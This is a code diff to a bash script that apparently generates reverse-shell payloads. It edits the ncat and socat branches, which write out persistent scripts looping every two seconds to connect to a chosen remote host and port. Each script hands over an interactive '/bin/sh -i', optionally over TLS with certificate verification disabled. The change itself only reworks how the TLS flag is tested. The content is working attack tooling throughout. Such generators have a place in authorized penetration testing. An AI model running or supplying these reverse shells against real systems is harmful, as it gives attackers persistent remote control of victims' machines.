@@ -447,23 +447,32 @@ EOF
             ;;
 
         ncat)
+            # SHELL_REVERSE_TLS is a 1/0 flag: test its value, never its presence.
+            local ncat_tls="" tls_label=""
+            if [ "${SHELL_REVERSE_TLS:-0}" = "1" ]; then ncat_tls="--ssl"; tls_label=" (TLS)"; fi
             cat > "${out}" << EOF
 #!/usr/bin/env bash
-# Ncat reverse shell${SHELL_REVERSE_TLS:+ (TLS)} (reconnects every 2s)
+# Ncat reverse shell${tls_label} (reconnects every 2s)
 while true; do
-    ncat ${SHELL_REVERSE_TLS:+--ssl} --exec "/bin/sh -i" ${rhost} ${rport}
+    ncat ${ncat_tls} --exec "/bin/sh -i" ${rhost} ${rport}
     sleep 2
 done
 EOF
             ;;
 
         socat)
+            local socat_from socat_label=""
+            if [ "${SHELL_REVERSE_TLS:-0}" = "1" ]; then
+                socat_from="OPENSSL:${rhost}:${rport},verify=0,"
+                socat_label=" (TLS)"
+            else
+                socat_from="TCP:${rhost}:${rport},"
+            fi
             cat > "${out}" << EOF
 #!/usr/bin/env bash
-# Socat reverse shell${SHELL_REVERSE_TLS:+ (TLS)} (reconnects every 2s)
+# Socat reverse shell${socat_label} (reconnects every 2s)
 while true; do
-    socat ${SHELL_REVERSE_TLS:+OPENSSL:${rhost}:${rport},verify=0,} \
-        ${SHELL_REVERSE_TLS:-TCP:${rhost}:${rport},}EXEC:'/bin/sh -i',pty,stderr,setsid,sigint,sane
+    socat ${socat_from}EXEC:'/bin/sh -i',pty,stderr,setsid,sigint,sane
     sleep 2
 done
 EOF
